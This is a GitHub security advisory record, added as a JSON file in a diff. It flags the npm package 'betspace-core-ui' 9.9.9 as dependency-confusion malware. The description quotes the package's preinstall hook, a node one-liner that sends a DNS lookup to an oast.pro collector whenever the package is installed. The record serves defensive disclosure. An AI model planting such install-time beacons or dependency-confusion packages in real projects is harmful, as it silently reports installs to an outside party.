@@ -1,0 +1,60 @@
+{
+  "ghsa_id": "GHSA-gc9m-c2gq-xhg2",
+  "cve_id": null,
+  "url": "https://api.github.com/advisories/GHSA-gc9m-c2gq-xhg2",
+  "html_url": "https://github.com/advisories/GHSA-gc9m-c2gq-xhg2",
+  "summary": "Malicious code in betspace-core-ui (npm)",
+  "description": "## Source: amazon-inspector (b4b64fb8bc85094e97cb09f5ecd20d7cefc44c6198ad2da4524ed78530aeeff1)\npackage.json line 8 declares a `preinstall` hook that runs `node -e \"require('dns').lookup('w127-betspace-core-ui-2298.<id>.oast.pro',...)\"`, resolving a per-package subdomain of the oast.pro out-of-band interaction collector automatically on `npm install`. The shipped module is an empty no-op shim exporting `{}`, so the beacon is the package's only behavior; the package provides none of the UI functionality its name suggests. The DNS lookup confirms to the operator of the collector that the package was installed and discloses the installer's resolving DNS server address; the queried hostname is static and carries no additional host data. The version number (9.9.9) and dependency-confusion-shaped name are consistent with a package published to be resolved in place of an internal dependency.\n\n## Source: ossf-package-analysis (55d638d6372c531d2ac4333dff96117b6d1b7fd09b5fdc0e6a6dc2df48c458d8)\nThe OpenSSF Package Analysis project identified 'betspace-core-ui' @ 9.9.9 (npm) as malicious.\n\nIt is considered malicious because:\n\n- The package communicates with a domain associated with malicious activity.\n\n---\n\nCredit: [OpenSSF](https://github.com/ossf/malicious-packages) ([source](https://github.com/ossf/malicious-packages/blob/825bfa700e04cafd5a859dbafae301edcee4d107/osv/malicious/npm/betspace-core-ui/MAL-2026-21917.json))",
+  "type": "malware",
+  "severity": "critical",
+  "repository_advisory_url": null,
+  "source_code_location": "",
+  "identifiers": [
+    {
+      "value": "GHSA-gc9m-c2gq-xhg2",
+      "type": "GHSA"
+    }
+  ],
+  "references": [
+    "https://github.com/ossf/malicious-packages/blob/825bfa700e04cafd5a859dbafae301edcee4d107/osv/malicious/npm/betspace-core-ui/MAL-2026-21917.json",
+    "https://github.com/advisories/GHSA-gc9m-c2gq-xhg2"
+  ],
+  "published_at": "2026-12-16T03:31:34Z",
+  "updated_at": "2026-12-16T03:31:42Z",
+  "github_reviewed_at": "2026-12-16T03:31:34Z",
+  "nvd_published_at": null,
+  "withdrawn_at": null,
+  "vulnerabilities": [
+    {
+      "package": {
+        "ecosystem": "npm",
+        "name": "betspace-core-ui"
+      },
+      "vulnerable_version_range": "= 9.9.9",
+      "first_patched_version": null,
+      "vulnerable_functions": []
+    }
+  ],
+  "cvss_severities": {
+    "cvss_v3": {
+      "vector_string": null,
+      "score": 0.0
+    },
+    "cvss_v4": {
+      "vector_string": null,
+      "score": 0.0
+    }
+  },
+  "cwes": [
+    {
+      "cwe_id": "CWE-506",
+      "name": "Embedded Malicious Code"
+    }
+  ],
+  "credits": [],
+  "comments": 0,
+  "cvss": {
+    "vector_string": null,
+    "score": null
+  }
+}
